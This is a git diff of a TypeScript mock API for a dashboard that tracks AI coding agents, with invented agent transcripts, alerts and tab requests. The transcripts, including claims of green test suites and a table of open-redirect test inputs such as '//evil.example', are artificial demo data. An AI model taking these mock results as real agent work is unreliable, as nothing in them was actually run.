-const PRUEBAS_MOCK = { titulo: 'Login federado', resumen: 'Probado contra Keycloak local en el celu y en la compu.', casos: [{ nombre: 'Entra con usuario válido', resultado: 'ok' }, { nombre: 'Vuelve a la página de origen', resultado: 'ok', detalle: 'Mantiene la sesión al volver.' }, { nombre: 'Token vencido en el pago', resultado: 'falla', detalle: 'Muestra pantalla en blanco en lugar del aviso.', evidencia: '/home/usuario/capturas/pago-vencido.png' }, { nombre: 'Cierre de sesión global', resultado: 'omitida', detalle: 'Falta el entorno de pruebas.' }] }
-const ANSWER_PRUEBAS = `Corrí las pruebas del login.\n\n${fence('pruebas', PRUEBAS_MOCK)}\n\nQuedó una falla para mirar.`
-
-const DIGEST_TURNS = [
-  { role: 'user' as const, text: 'armá la distribución de CloudFront para las imágenes de la tienda' },
-  { role: 'claude' as const, text: 'Revisé el bucket actual: las imágenes de producto viven en `img/p/` y los assets del theme en `themes/`. Propongo una distribución con dos orígenes y behaviors por prefijo.\n\nRutas tocadas: `/home/usuario/proyectos/tienda-demo/infra/terraform/modules/cloudfront/distribution_images_and_theme_assets.tf` y `/home/usuario/proyectos/tienda-demo/infra/terraform/environments/uat/main.tf`.' },
-  { role: 'user' as const, text: 'dale, y cuidá los headers de cache' },
-  { role: 'claude' as const, text: '## Plan\nListo el plan en `plans/cloudfront-tienda.md`:\n\n- `img/p/*` → TTL 30 días, invalidación por prefijo\n- `themes/*` → versionado por hash\n- headers: `Cache-Control: public, max-age=2592000, immutable`\n\n```hcl\nordered_cache_behavior {\n  path_pattern     = "img/p/*"\n  target_origin_id = "s3-products-images-uat-us-east-1"\n  min_ttl          = 0\n  default_ttl      = 2592000\n}\n```\n\nFalta confirmar si separamos buckets.' },
-  { role: 'user' as const, text: 'separalos, pero que el de theme siga versionado' },
-  { role: 'claude' as const, text: 'Hecho. Dos buckets, `demo-tienda-img` y `demo-tienda-theme`, cada uno con su origen y su OAC. Corrí `terraform validate` y da verde; el `plan` muestra 6 recursos nuevos y 0 destruidos.\n\nQuedan dos decisiones tuyas:\n1. ¿Invalidación automática en cada deploy del theme?\n2. ¿Dominio propio `img.acme.com` o el de CloudFront?' },
-]
-
-
-const SHOT_ID = '20261031-101500-error-checkout.png'
 const svgUrl = (a: string, b: string, label: string) =>
   `data:image/svg+xml,${encodeURIComponent(
     `<svg xmlns="http://www.w3.org/2000/svg" width="480" height="360"><defs><linearGradient id="g" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="${a}"/><stop offset="1" stop-color="${b}"/></linearGradient></defs><rect width="480" height="360" fill="url(#g)"/><rect x="40" y="48" width="400" height="56" rx="10" fill="rgba(255,255,255,.18)"/><rect x="40" y="128" width="260" height="14" rx="7" fill="rgba(255,255,255,.35)"/><rect x="40" y="156" width="340" height="14" rx="7" fill="rgba(255,255,255,.25)"/><text x="40" y="300" font-family="monospace" font-size="22" fill="white">${label}</text></svg>`,
   )}`
 
-const FLOW: Array<[string, Array<[string, string]>, string]> = [
-  ['Revisá por qué falla el callback OIDC cuando viene return_to', [['Grep', 'return_to'], ['Read', '/home/usuario/proyectos/tienda-demo/modules/oidc/src/Controller/CallbackController.php'], ['Read', '/home/usuario/proyectos/tienda-demo/modules/oidc/src/Service/ReturnToResolver.php']], 'El callback descarta `return_to` cuando la sesión se regenera antes de leerlo. Lo guardo en el `state` firmado en lugar de la sesión.\n\n```php\n$state = $this->signer->sign([\'nonce\' => $nonce, \'return_to\' => $returnTo]);\n```'],
-  ['Dale, y que valide que sea una ruta interna', [['Edit', '/home/usuario/proyectos/tienda-demo/modules/oidc/src/Service/ReturnToResolver.php'], ['Edit', '/home/usuario/proyectos/tienda-demo/modules/oidc/src/Controller/CallbackController.php'], ['Write', '/home/usuario/proyectos/tienda-demo/modules/oidc/tests/Unit/ReturnToResolverTest.php'], ['Bash', 'composer run tests -- --filter ReturnToResolverTest'], ['Bash', 'composer run cs-fix'], ['Read', '/home/usuario/proyectos/tienda-demo/modules/oidc/composer.json'], ['Grep', 'ReturnToResolver'], ['Bash', 'git diff --stat'], ['Edit', '/home/usuario/proyectos/tienda-demo/modules/oidc/README.md'], ['Bash', 'composer run tests'], ['Glob', 'modules/oidc/**/*.php'], ['Bash', 'git status --short']], '## Listo\nAhora `return_to` solo acepta rutas relativas de la tienda; cualquier otra cosa cae en `/`.\n\n- 9 casos nuevos de test (rutas absolutas, `//host`, esquemas raros)\n- suite del módulo en verde: **38 tests, 0 fallas**\n\n| Entrada | Resultado |\n|---|---|\n| `/mi-cuenta` | `/mi-cuenta` |\n| `//evil.example` | `/` |\n| `https://evil.example` | `/` |'],
-  ['Mirá este error que me tira el checkout con el login federado', [['Read', '/home/usuario/Proyectos/orquestador/data/uploads/' + SHOT_ID]], 'Veo el error: el token expira mientras el cliente completa el pago. Es independiente del `return_to`; lo anoto como pendiente aparte.'],
-  ['Probalo contra Keycloak local', [['Bash', 'docker compose -f docker/keycloak/compose.yml up -d'], ['Bash', 'curl -s localhost:8081/realms/acme/.well-known/openid-configuration'], ['Bash', 'php bin/console oidc:smoke --realm=acme']], 'Funciona contra Keycloak local: login, redirect y vuelta a `/mi-cuenta` con la sesión intacta.\n\n¿Querés que lo suba ya al MR o prefieres revisarlo primero?'],
-]
-
 const transcripts = new Map<string, TranscriptItem[]>()
+const SESION_PRINCIPAL = 'mock-w1-p1'
+const ticketDe = (sid: string) =>
+  ({
+    'mock-w1-p1': `DEMO-40 - ${tx('Panel de recetas', 'Recipes panel')}`,
+    'mock-wC-p2': `DEMO-42 - ${tx('Filtros del catálogo', 'Catalog filters')}`,
+    'mock-wC-p3': `DEMO-43 - ${tx('Estilos del carrito', 'Cart styles')}`,
+  })[sid] ?? ''
 
-function transcriptFor(sid: string): TranscriptItem[] {
+function transcriptFor(sid: string, ag?: Agent): TranscriptItem[] {
   const hit = transcripts.get(sid)
   if (hit) return hit
   const out: TranscriptItem[] = []
   let t = Date.now() - 160 * 60_000
   const tick = () => new Date((t += 70_000)).toISOString()
+  const user = (text: string) => out.push({ kind: 'user', text, name: '', summary: '', ts: tick() })
+  const claude = (text: string, extra: Partial<TranscriptItem> = {}) => out.push({ kind: 'claude', text, name: '', summary: '', ts: tick(), ...extra })
+  if (sid !== SESION_PRINCIPAL) {
+    const q = preguntasChat()
+    user(q.corto)
+    out.push({ kind: 'tool', text: '', name: 'Read', summary: `${ag?.cwd ?? PROYECTOS}/README.md`, ts: tick() })
+    claude(ag?.pending || ag?.doing || tx('Sigo con la tarea.', 'Still on the task.'))
+    transcripts.set(sid, out)
+    return out
+  }
+  const q = preguntasChat()
+  const rondas = rondasChat()
   for (let round = 0; round < 6; round++) {
-    if (round === 5) out.push({ kind: 'compact', text: 'Resumen de la conversación hasta acá.\n\n- Se arregló `return_to` en el callback OIDC guardándolo en el `state` firmado.\n- Quedan pendientes los tests contra Keycloak local.', name: '', summary: '', ts: tick(), compact: { trigger: 'auto', pre: 228_986, post: 22_618 } })
-    for (const [ask, tools, answer] of FLOW) {
-      let text = ask
-      if (ask.startsWith('Mirá este error')) text = `${ask} (Adjunto: /home/usuario/Proyectos/orquestador/data/uploads/${SHOT_ID})`
-      out.push({ kind: 'user', text, name: '', summary: '', ts: tick() })
+    if (round === 5) out.push({ kind: 'compact', text: textoCompactacion(), name: '', summary: '', ts: tick(), compact: { trigger: 'auto', pre: 228_986, post: 22_618 } })
+    for (const [i, [ask, tools, answer]] of rondas.entries()) {
+      user(i === 2 ? `${ask} (Adjunto: ${UPLOADS}/${SHOT_ID})` : ask)
       for (const [name, summary] of tools) out.push({ kind: 'tool', text: '', name, summary, ts: tick() })
-      out.push({ kind: 'claude', text: answer, name: '', summary: '', ts: tick() })
+      claude(answer)
     }
   }
-  out.push({ kind: 'claude', text: 'Antes de seguir necesito que elijas cómo lo encaro.\n\n```opciones\n{\"pregunta\": \"¿Qué hacemos con el sumario de la fila?\", \"opciones\": [{\"label\": \"Recortarlo\", \"detalle\": \"Solo lo último, más un botón para abrir el chat\", \"recomendada\": true}, {\"label\": \"Sacarlo\", \"detalle\": \"La fila abre directo el chat\"}, {\"label\": \"Dejarlo como está\"}]}\n```\n\nSi ninguna te cierra, decime y lo pensamos de nuevo.', name: '', summary: '', ts: tick() })
-  out.push({ kind: 'user', text: 'explicame cómo Tienda se comunica con los servicios', name: '', summary: '', ts: tick() })
-  out.push({ kind: 'tool', text: '', name: 'Artifact', summary: 'tablero-reservas.html', ts: tick(), lib_ids: [MOCK_LIB_IDS.html, MOCK_LIB_IDS.image] })
+  claude(respuestaOpcion())
+  user(q.secuencia)
+  out.push({ kind: 'tool', text: '', name: 'Artifact', summary: 'panel-recetas.html', ts: tick(), lib_ids: [MOCK_LIB_IDS.html, MOCK_LIB_IDS.image] })
   out.push({ kind: 'imagenes', text: '', name: '', summary: '', ts: tick(), fotos: [{ id: MOCK_LIB_IDS.captura1 }] })
-  out.push({ kind: 'claude', text: ANSWER_DIAGRAMA_SEQ, name: '', summary: '', ts: tick(), lib_ids: [MOCK_LIB_IDS.secuencia] })
-  out.push({ kind: 'user', text: 'y cómo cocino un bife?', name: '', summary: '', ts: tick() })
-  out.push({ kind: 'claude', text: ANSWER_DIAGRAMA_PROC, name: '', summary: '', ts: tick() })
-  out.push({ kind: 'claude', text: ANSWER_MULTI, name: '', summary: '', ts: tick() })
-  out.push({ kind: 'claude', text: ANSWER_PRUEBAS, name: '', summary: '', ts: tick() })
-  out.push({ kind: 'claude', text: ANSWER_DIAGRAMAS_REALES, name: '', summary: '', ts: tick(), lib_ids: [MOCK_LIB_IDS.mensaje, MOCK_LIB_IDS.bife, MOCK_LIB_IDS.llano] })
-  out.push({ kind: 'user', text: 'mostrame un diagrama de cómo se conecta todo', name: '', summary: '', ts: tick() })
+  claude(respuestaDiagramaSecuencia(diagramaSecuencia()), { lib_ids: [MOCK_LIB_IDS.secuencia] })
+  user(q.bife)
+  claude(respuestaDiagramaProceso(diagramaProceso()))
+  claude(respuestaMulti())
+  user(q.plan)
+  claude(respuestaPlan())
+  user(q.pruebas)
+  claude(respuestaPruebas())
+  claude(respuestaAvance())
+  user(q.tablero)
+  claude(respuestaTablero())
+  user(q.grafico)
+  claude(respuestaGrafico())
+  claude(respuestaDiagramasReales(diagramaMensajeLlano(), diagramaMensaje(), diagramaBife(), diagramaLargo()), { lib_ids: [MOCK_LIB_IDS.mensaje, MOCK_LIB_IDS.bife, MOCK_LIB_IDS.llano] })
+  user(q.diagrama)
   out.push({
     kind: 'imagenes',
     text: '',
     name: '',
     summary: '',
     ts: tick(),
-    fotos: [
-      MOCK_LIB_IDS.captura1,
-      MOCK_LIB_IDS.captura2,
-      MOCK_LIB_IDS.captura3,
-      MOCK_LIB_IDS.captura4,
-      MOCK_LIB_IDS.captura5,
-      MOCK_LIB_IDS.captura6,
-      MOCK_LIB_IDS.captura7,
-    ].map((id) => ({ id })),
+    fotos: [MOCK_LIB_IDS.captura1, MOCK_LIB_IDS.captura2, MOCK_LIB_IDS.captura3, MOCK_LIB_IDS.captura4, MOCK_LIB_IDS.captura5, MOCK_LIB_IDS.captura6, MOCK_LIB_IDS.captura7].map((id) => ({ id })),
   })
-  out.push({ kind: 'claude', text: ANSWER_DIAGRAMA, name: '', summary: '', ts: tick(), lib_ids: [MOCK_LIB_IDS.diagramaArq, MOCK_LIB_IDS.diagramaChico] })
+  claude(respuestaDiagramaArq(diagramaArq(), diagramaChico()), { lib_ids: [MOCK_LIB_IDS.diagramaArq, MOCK_LIB_IDS.diagramaChico] })
   transcripts.set(sid, out)
   return out
 }
 
 const slug = (name: string) => name.toLowerCase().replace(/\.[^.]+$/, '').replace(/[^a-z0-9]+/g, '-').replace(/^-|-$/g, '').slice(0, 40) || 'archivo'
 const dataUrls = new Map<string, string>()
+const videoInicio = new Map<string, number>()
 
 const mockStart = Date.now()
 
@@ -368,39 +340,67 @@ function mockAvisos(): Aviso[] {
   const mk = (id: number, ts: number, kind: Aviso['kind'], titulo: string, cuerpo: string, extra: Partial<Aviso> = {}): Aviso => ({
     id, ts, kind, titulo, cuerpo, session_id: '', pane_id: '', fecha: '', mr: '', tag: '', entregado: true, leido: false, motivo: '', ...extra,
   })
+  const revisar = tx('Revisá la sesión en Colmena.', 'Check the session in Colmena.')
   return [
-    mk(1, ayerAt(10, 12), 'done', 'Acme terminó', 'Revisá la sesión en Colmena.', { session_id: 'mock-wG-p1' }),
-    mk(3, ayerAt(18, 5), 'terminal', 'Se escribió en una terminal', 'Revisá la actividad de terminales.', { pane_id: 'wS:t2' }),
-    mk(4, hoyAt(9, 30), 'asks', 'Acme te pregunta', '¿Aplico la migración en la base local o armo un script aparte?', { session_id: 'mock-wG-p1' }),
-    mk(5, hoyAt(11, 2), 'blocked', 'Acme espera una aprobación', 'Quiere ejecutar un comando fuera del proyecto.', { session_id: 'mock-wG-p1' }),
-    mk(6, hoyAt(12, 45), 'test', 'Colmena', 'Las notificaciones funcionan.', { entregado: false }),
-    mk(7, hoyAt(13, 10), 'done', 'Orquestador terminó', 'Revisá la sesión en Colmena.', { session_id: 'mock-wG-p1', entregado: false }),
-    mk(8, hoyAt(13, 40), 'mr', 'Falló el pipeline', 'tienda !412: feat: checkout con cuotas sin interés', { mr: '101:412' }),
+    mk(1, ayerAt(10, 12), 'done', tx('Obrera Cursor terminó', 'Cursor worker finished'), revisar, { session_id: 'mock-wC-p3' }),
+    mk(2, ayerAt(14, 30), 'cierre', tx('Se cerró una pestaña', 'A tab was closed'), tx('Se cerró la pestaña «Prueba de feed».', 'The tab "Feed test" was closed.'), { pane_id: 'wS:t9' }),
+    mk(3, ayerAt(18, 5), 'terminal', tx('Se escribió en una terminal', 'Something was typed in a terminal'), tx('Revisá la actividad de terminales.', 'Check the terminal activity.'), { pane_id: 'wS:t2' }),
+    mk(4, hoyAt(9, 30), 'asks', tx('Claude te pregunta', 'Claude is asking you'), tx('¿Cuál de las tres opciones preferís?', 'Which of the three options do you prefer?'), { session_id: 'mock-w1-p1' }),
+    mk(5, hoyAt(11, 2), 'blocked', tx('Claude espera una aprobación', 'Claude is waiting for approval'), tx('Quiere levantar los contenedores de la web y la API.', 'It wants to start the web and API containers.'), { session_id: 'mock-w5-pF' }),
+    mk(6, hoyAt(12, 45), 'test', 'Colmena', tx('Las notificaciones funcionan.', 'Notifications are working.'), { entregado: false }),
+    mk(7, hoyAt(13, 10), 'done', tx('Claude terminó en la API de pagos', 'Claude finished in the payments API'), revisar, { session_id: 'mock-wP-p1', entregado: false }),
+    mk(8, hoyAt(13, 40), 'mr', tx('Falló el pipeline', 'The pipeline failed'), `tienda-demo !412: ${tx('feat: checkout con cuotas sin interés', 'feat: checkout with interest-free installments')}`, { mr: '101:412' }),
+    mk(9, hoyAt(13, 55), 'vigia', tx('MR !31: pipeline en verde', 'MR !31: pipeline green'), tx('El pipeline de api-pagos-demo pasó; ya podés revisarlo.', 'The api-pagos-demo pipeline passed; you can review it now.'), { mr: '102:31' }),
+    mk(10, hoyAt(14, 5), 'encadenar', tx('Obrera Claude arrancó la tarea siguiente', 'Claude worker started the next task'), tx('DEMO-42 terminó y arrancó DEMO-44 en una copia aparte.', 'DEMO-42 finished and DEMO-44 started in a separate copy.'), { session_id: 'mock-wC-p2' }),
+    mk(11, hoyAt(14, 20), 'entorno', tx('Entornos: puerto ocupado', 'Environments: port in use'), tx('El puerto 8080 ya está en uso; el compose de la web no pudo levantar.', 'Port 8080 is already in use; the web compose could not start.'), { session_id: 'mock-w5-pF' }),
+    mk(12, hoyAt(14, 30), 'progreso', tx('Obrera Claude va por la mitad', 'Claude worker is halfway there'), tx('Filtros del catálogo: pasan 14 de 18 tests.', 'Catalog filters: 14 of 18 tests pass.'), { session_id: 'mock-wC-p2' }),
+    mk(13, hoyAt(14, 40), 'pestana', tx('Obrera Claude pide abrir una pestaña', 'Claude worker asks to open a tab'), tx('Quiere abrir una pestaña en tienda-demo para probar el carrito.', 'It wants to open a tab in tienda-demo to try the cart.'), { session_id: 'mock-wC-p2', pedido: '550e8400-e29b-41d4-a716-446655440000' }),
+    mk(14, hoyAt(14, 50), 'trabada', tx('Gemini parece trabada en el blog', 'Gemini looks stuck on the blog'), tx('Hace 9 minutos lee el mismo archivo sin avanzar.', 'For 9 minutes it has been reading the same file without progress.'), { session_id: 'mock-wS-p1' }),
     ...avisosMockExtra,
   ].sort((a, b) => a.id - b.id)
 }
 
 export function createMockApi(onUnauthorized: () => void): Api {
-  let board = withCtx(seed())
-  attachTerminales(board)
+  const peor = esDatosPeor(location.search, import.meta.env.DEV)
+  let board = peor ? tableroPeor() : withCtx(seed())
+  transcripts.clear()
+  const dialogs = mockDialogs()
+  const mockPedidos = pedidosDe(dialogs)
+  if (!peor) attachTerminales(board)
   const library = createMockLibrary()
+  const charla = [
+    tx('Ana: Arrancamos con el estado de la lista de compras.', 'Ana: Let\'s start with the status of the shopping list.'),
+    tx('Bruno: El filtro por ingrediente tarda con muchas recetas.', 'Bruno: The ingredient filter is slow with many recipes.'),
+    tx('Carla: Lo pasamos a una búsqueda con índice y medimos de nuevo.', 'Carla: Let\'s move it to an indexed search and measure again.'),
+    tx('Ana: Dale, lo dejo en las pendientes de la semana.', 'Ana: Sounds good, I\'ll add it to the weekly to-dos.'),
+  ].join('\n')
   let fails = 0
   let logged = new URLSearchParams(location.search).get('mock') !== 'login'
   const history: ChatMessage[] = []
   const sentIds = new Set<string>()
   let onSession: ((e: SessionEvent) => void) | undefined
   let emitBoard: ((b: Board) => void) | undefined
+  let onResueltos: (() => void) | undefined
+  const ahoraS = () => Math.floor(Date.now() / 1000)
+  let resueltos: PedidoResuelto[] = [
+    { id: '550e8400-e29b-41d4-a716-4466554400a1', accion: 'tarea', titulo: 'Tarea de ejemplo', estado: 'lanzada', origen: { session_id: 'mock-w1-p1', pane_id: 'w1:p1' }, pane_id: 'wC:p2', ts: ahoraS() - 600 },
+    { id: '550e8400-e29b-41d4-a716-4466554400a2', accion: 'abrir', titulo: 'Pestaña de ejemplo', estado: 'rechazada', origen: { session_id: 'mock-w1-p1', pane_id: 'w1:p1' }, ts: ahoraS() - 1800 },
+  ]
+  const dejarResuelto = (id: string, estado: 'lanzada' | 'rechazada', pane_id?: string) => {
+    resueltos = [{ id, accion: 'abrir', titulo: 'Pedido de ejemplo', estado, origen: { session_id: 'mock-w1-p1', pane_id: 'w1:p1' }, ...(pane_id ? { pane_id } : {}), ts: ahoraS() }, ...resueltos.filter((r) => r.id !== id)]
+    onResueltos?.()
+  }
   const held = new Map<string, string[]>()
   const closed = new Map<string, { ok: boolean; sesiones: { session_id: string | null; cwd: string; titulo: string }[]; event: ChatMessage | null }>()
 
   const closePreview = (tipo: 'tab' | 'workspace', targetId: string): ClosePreview => {
     const w = tipo === 'workspace' ? board.workspaces.find((x) => x.id === targetId) : board.workspaces.find((x) => x.tabs.some((t) => t.id === targetId))
     const tabs = tipo === 'workspace' ? w?.tabs : w?.tabs.filter((t) => t.id === targetId)
-    if (!w || !tabs?.length) throw new ApiError(404, 'Ya no existe')
+    if (!w || !tabs?.length) throw new ApiError(404, tx('Ya no existe', 'It no longer exists'))
     if (w.pinned) {
-      if (tipo === 'workspace' || w.tabs.length < 2) throw new ApiError(400, 'Ese workspace está protegido')
+      if (tipo === 'workspace' || w.tabs.length < 2) throw new ApiError(400, tx('Ese workspace está protegido', 'That workspace is protected'))
       if (tabs[0].agents.length || tabs[0].terminales?.some((t) => t.proceso === 'claude'))
-        throw new ApiError(403, 'Ese tab del workspace protegido tiene una sesión de Claude')
+        throw new ApiError(403, tx('Ese tab del workspace protegido tiene una sesión de IA', 'That tab of the protected workspace has an AI session'))
     }
     const panes = tabs.flatMap((t): ClosePane[] =>
       t.agents.length
@@ -423,7 +423,8 @@ export function createMockApi(onUnauthorized: () => void): Api {
       huella: `mock-${tipo}-${targetId}-${panes.map((x) => `${x.pane_id}:${x.status}`).join(',')}`,
     }
   }
-  setUploadSrc((id) => dataUrls.get(id) ?? (id === SHOT_ID ? svgUrl('#d0533a', '#7a1f3d', 'checkout · 401 token expirado') : svgUrl('#2f6b5a', '#17313a', id)))
+  setPosterSrc((id) => svgUrl('#3b4a6b', '#141b2b', id.replace(/^\d{8}-\d{6}-/, '')))
+  setUploadSrc((id) => dataUrls.get(id) ?? (id === SHOT_ID ? svgUrl('#d0533a', '#7a1f3d', tx('chat · 401 token vencido', 'chat · 401 expired token')) : svgUrl('#2f6b5a', '#17313a', id)))
 
   const todos = () => board.workspaces.flatMap((w) => w.tabs.flatMap((t) => t.agents))
   const agentOf = (pane: string) => todos().find((x) => x.pane_id === pane)
@@ -434,8 +435,8 @@ export function createMockApi(onUnauthorized: () => void): Api {
     ag.last_activity = new Date().toISOString()
     onSession?.({ session_id: sid, mtime: String(Date.now() / 1000) })
     setTimeout(() => {
-      list.push({ kind: 'tool', text: '', name: 'Read', summary: '/home/usuario/Proyectos/orquestador/README.md', ts: new Date().toISOString() })
-      list.push({ kind: 'claude', text: 'Recibido, lo reviso y te cuento.', name: '', summary: '', ts: new Date().toISOString() })
+      list.push({ kind: 'tool', text: '', name: 'Read', summary: `${ag.cwd}/README.md`, ts: new Date().toISOString() })
+      list.push({ kind: 'claude', text: tx('Recibido, lo reviso y te cuento.', 'Got it, I will look into it and report back.'), name: '', summary: '', ts: new Date().toISOString() })
       onSession?.({ session_id: sid, mtime: String(Date.now() / 1000) })
     }, 1800)
   }
@@ -446,12 +447,14 @@ export function createMockApi(onUnauthorized: () => void): Api {
   let atajosMock: Record<string, string> = {}
   let ordenTablero: string[] = []
   let plegadasTablero: string[] = []
+  let desplegadasTablero: string[] = []
+  let permisosAjustesMock = { desde_app: false, origen: 'config' as 'app' | 'config', espera: 120 }
   let ordenPestanas: Record<string, string[]> = {}
   const avisos = mockAvisos()
   const need = () => {
     if (!logged) {
       onUnauthorized()
-      throw new ApiError(401, 'No autenticado')
+      throw new ApiError(401, tx('No autenticado', 'Not signed in'))
     }
   }
 
@@ -462,7 +465,7 @@ export function createMockApi(onUnauthorized: () => void): Api {
     pick.status = cycle[pick.status]
     pick.last_activity = new Date().toISOString()
     pick.asks_user = pick.status === 'blocked'
-    if (pick.status === 'working') pick.pending = 'Trabajando… ' + pick.pending.replace(/^Trabajando… /, '')
+    if (pick.status === 'working') pick.pending = tx('Trabajando… ', 'Working… ') + pick.pending.replace(/^(Trabajando|Working)… /, '')
     for (const w of board.workspaces) {
       const st = w.tabs.flatMap((t) => t.agents.map((x) => x.status))
       w.status = st.includes('blocked') ? 'blocked' : st.includes('working') ? 'working' : st.every((s) => s === 'done') ? 'done' : 'idle'
@@ -506,10 +509,10 @@ export function createMockApi(onUnauthorized: () => void): Api {
     },
     async login(pin) {
       await sleep(450)
-      if (fails >= 5) throw new ApiError(429, 'Demasiados intentos', 600)
+      if (fails >= 5) throw new ApiError(429, tx('Demasiados intentos', 'Too many attempts'), 600)
       if (pin !== '1234') {
         fails++
-        throw new ApiError(fails >= 5 ? 429 : 401, fails >= 5 ? 'Demasiados intentos' : 'PIN incorrecto', fails >= 5 ? 600 : null)
+        throw new ApiError(fails >= 5 ? 429 : 401, fails >= 5 ? tx('Demasiados intentos', 'Too many attempts') : tx('PIN incorrecto', 'Wrong PIN'), fails >= 5 ? 600 : null)
       }
       logged = true
     },
@@ -521,12 +524,17 @@ export function createMockApi(onUnauthorized: () => void): Api {
     async getOrdenTablero() {
       await sleep(80)
       need()
-      return { orden: [...ordenTablero], pestanas: { ...ordenPestanas }, plegadas: [...plegadasTablero], silenciadas: [] }
+      return { orden: [...ordenTablero], pestanas: { ...ordenPestanas }, plegadas: [...plegadasTablero], desplegadas: [...desplegadasTablero], silenciadas: [] }
     },
     async setPlegadas(plegadas) {
       await sleep(120)
       need()
       plegadasTablero = [...plegadas]
+    },
+    async setDesplegadas(desplegadas) {
+      await sleep(120)
+      need()
+      desplegadasTablero = [...desplegadas]
     },
     async setSilencio() {
       await sleep(120)
@@ -535,6 +543,21 @@ export function createMockApi(onUnauthorized: () => void): Api {
     async irAPc() {
       await sleep(120)
       need()
+    },
+    async pasarAModoAuto() {
+      await sleep(120)
+      need()
+    },
+    async getPermisosAjustes() {
+      await sleep(60)
+      need()
+      return { ...permisosAjustesMock }
+    },
+    async setPermisosAjustes(desdeApp) {
+      await sleep(120)
+      need()
+      permisosAjustesMock = { desde_app: desdeApp, origen: 'app', espera: permisosAjustesMock.espera }
+      return { ...permisosAjustesMock }
     },
     async getAtajos() {
       await sleep(60)
@@ -563,14 +586,15 @@ export function createMockApi(onUnauthorized: () => void): Api {
       ordenPestanas = next
       onOrdenPestanas?.({ grupo, orden: [...orden] })
     },
-    subscribeBoard({ onBoard, onState, onSession: onSessionEvent, onAviso, onOrdenTablero: onOrdenTableroCb, onOrdenPestanas: onOrdenPestanasCb }) {
+    subscribeBoard({ onBoard, onState, onSession: onSessionEvent, onAviso, onPedidosResueltos: onResueltosCb, onOrdenTablero: onOrdenTableroCb, onOrdenPestanas: onOrdenPestanasCb }) {
       onSession = onSessionEvent
+      onResueltos = onResueltosCb
       onOrdenTablero = onOrdenTableroCb
       onOrdenPestanas = onOrdenPestanasCb
       const avisoT = setTimeout(() => {
         if (new URLSearchParams(location.search).has('static')) return
         const id = Math.max(...avisos.map((a) => a.id)) + 1
-        avisos.push({ id, ts: Math.floor(Date.now() / 1000), kind: 'done', titulo: 'Orquestador terminó', cuerpo: 'Listo el historial de avisos.', session_id: 'mock-wG-p1', pane_id: '', fecha: '', mr: '', tag: '', entregado: true, leido: false, motivo: '' })
+        avisos.push({ id, ts: Math.floor(Date.now() / 1000), kind: 'done', titulo: tx('Obrera Cursor terminó', 'Cursor worker finished'), cuerpo: tx('Listo el historial de avisos.', 'The alert history is ready.'), session_id: 'mock-wC-p3', pane_id: '', fecha: '', mr: '', tag: '', entregado: true, leido: false, motivo: '' })
         onAviso?.(id)
       }, 20_000)
       emitBoard = onBoard
@@ -604,14 +628,14 @@ export function createMockApi(onUnauthorized: () => void): Api {
     postTerminalesNuevaTarea: (body) => mockTerminalesNuevaTarea(body),
     postTerminalesNuevaTareaConfiar: async () => ({ ok: true as const }),
     postBorrarCopia: () => mockBorrarCopia(),
-    getLimpiezaCopias: async () => [],
+    getLimpiezaCopias: async () => copiasHuerfanas(),
     getSesionesViejas: async () => [
       {
         session_id: '6f1c1e0b-4a55-4e1d-9d33-1f3c2a7d9e10',
-        titulo: 'Mock vieja',
-        carpeta: '/mock/proyecto',
+        titulo: tx('Sesión vieja de ejemplo', 'Sample old session'),
+        carpeta: '/home/usuario/proyectos/tienda-demo',
         ultimo_ts: new Date().toISOString(),
-        ultima_frase: 'última línea de prueba',
+        ultima_frase: tx('Última línea de la sesión.', 'Last line of the session.'),
       },
     ],
     postBifurcar: async () => ({ ok: true as const, sesion: '00000000-0000-4000-8000-0000000000aa' }),
@@ -633,6 +657,17 @@ export function createMockApi(onUnauthorized: () => void): Api {
       if (!incluirPrueba) pool = pool.filter((a) => !a.prueba)
       return { items: pool.slice(0, limite), hayMas: pool.length > limite, noLeidos: avisos.filter((a) => a.id > avisosLeidos).length, leidosHasta: avisosLeidos }
     },
+    async getPedidosResueltos() {
+      await sleep(60)
+      need()
+      return resueltos.map((r) => ({ ...r }))
+    },
+    async descartarPedidoResuelto(id) {
+      await sleep(60)
+      need()
+      resueltos = resueltos.filter((r) => r.id !== id)
+      onResueltos?.()
+    },
     async getPedidosPestana() {
       await sleep(80)
       need()
@@ -640,19 +675,19 @@ export function createMockApi(onUnauthorized: () => void): Api {
       return [
         {
           id: '550e8400-e29b-41d4-a716-446655440000',
-          carpeta: '/mock/proyecto',
-          mensaje: 'Mensaje de prueba',
-          origen: { pane_id: 'w1:p1', nombre: 'Mock', session_id: 'mock-w1-p1' },
+          carpeta: `${PROYECTOS}/tienda-demo`,
+          mensaje: tx('Probá el carrito con una tarjeta rechazada', 'Try the cart with a declined card'),
+          origen: { pane_id: 'wC:p2', nombre: tx('Obrera Claude', 'Claude worker'), session_id: 'mock-wC-p2' },
           ts: now,
           vence: now + 600,
         },
         {
           id: '550e8400-e29b-41d4-a716-446655440001',
-          carpeta: '/mock/proyecto',
+          carpeta: `${PROYECTOS}/blog-estatico`,
           mensaje: '',
           accion: 'cerrar' as const,
-          cierre: { objetivo: 'pestana' as const, tipo: 'tab' as const, target_id: 'w2:t1', label: 'Pestaña de ejemplo', workspace_label: 'Tarjeta de ejemplo', carpeta: '/mock/proyecto', sesiones: 1, terminales: 0 },
-          origen: { pane_id: 'w1:p1', nombre: 'Mock', session_id: 'mock-w1-p1' },
+          cierre: { objetivo: 'pestana' as const, tipo: 'tab' as const, target_id: 'wS:t2', label: '2', workspace_label: tx('Blog estático', 'Static blog'), carpeta: `${PROYECTOS}/blog-estatico`, sesiones: 1, terminales: 0 },
+          origen: { pane_id: 'wC:p2', nombre: tx('Obrera Claude', 'Claude worker'), session_id: 'mock-wC-p2' },
           ts: now,
           vence: now + 600,
         },
@@ -661,16 +696,18 @@ export function createMockApi(onUnauthorized: () => void): Api {
     async abrirPedidoPestana(id) {
       await sleep(80)
       need()
-      return { ok: true as const, pane_id: 'w1:p2', pegado: true }
+      dejarResuelto(id, 'lanzada', 'w1:p4')
+      return { ok: true as const, pane_id: 'w1:p4', pegado: true }
     },
     async vistaCierrePedido() {
       await sleep(80)
       need()
       return { trabajando: false, estados: [], huella: 'mock' }
     },
-    async rechazarPedidoPestana() {
+    async rechazarPedidoPestana(id) {
       await sleep(80)
       need()
+      dejarResuelto(id, 'rechazada')
       return { ok: true as const }
     },
     async marcarAvisosLeidos(hasta) {
@@ -716,33 +753,42 @@ export function createMockApi(onUnauthorized: () => void): Api {
     async getLibraryCharla() {
       await sleep(150)
       need()
